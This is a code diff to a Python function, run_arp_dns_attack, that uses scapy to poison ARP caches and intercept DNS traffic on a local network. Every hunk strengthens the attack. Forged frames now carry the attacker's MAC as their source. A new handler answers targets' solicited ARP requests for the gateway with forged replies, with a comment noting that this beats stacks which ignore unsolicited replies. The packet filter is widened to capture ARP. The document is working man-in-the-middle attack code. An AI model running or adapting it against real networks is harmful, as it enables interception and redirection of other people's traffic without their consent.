@@ -196,7 +196,7 @@ def run_arp_dns_attack(
             flush=True,
         )
     for ip, mac in target_macs.items():
-        poisons[ip] = scapy["Ether"](dst=mac) / scapy["ARP"](
+        poisons[ip] = scapy["Ether"](src=attacker_mac, dst=mac) / scapy["ARP"](
             op=2,
             psrc=params.gateway_ip,
             pdst=ip,
@@ -208,6 +208,27 @@ def run_arp_dns_attack(
 
     def handle(packet) -> None:
         if stop_event.is_set():
+            return
+        # Answer the target's own ARP requests for the gateway with our MAC.
+        # Some modern stacks ignore unsolicited replies but always honor a
+        # reply to their solicited who-has request.
+        if packet.haslayer(scapy["ARP"]) and packet.haslayer(scapy["Ether"]):
+            arp = packet[scapy["ARP"]]
+            if int(arp.op) == 1 and str(arp.pdst) == params.gateway_ip:
+                requester_ip = str(arp.psrc)
+                requester_mac = str(packet[scapy["Ether"]].src).lower()
+                if requester_ip in target_macs:
+                    forged = (
+                        scapy["Ether"](src=attacker_mac, dst=requester_mac)
+                        / scapy["ARP"](
+                            op=2,
+                            psrc=params.gateway_ip,
+                            hwsrc=attacker_mac,
+                            pdst=requester_ip,
+                            hwdst=requester_mac,
+                        )
+                    )
+                    scapy["sendp"](forged, iface=params.iface, verbose=False)
             return
         if packet.haslayer(scapy["IP"]):
             src_ip = str(packet[scapy["IP"]].src)
@@ -275,7 +296,7 @@ def run_arp_dns_attack(
 
     sniffer = scapy["AsyncSniffer"](
         iface=params.iface,
-        filter=" or ".join(f"host {ip}" for ip in target_ips) + " or udp port 53",
+        filter=" or ".join(f"host {ip}" for ip in target_ips) + " or udp port 53 or arp",
         prn=handle,
         store=False,
     )
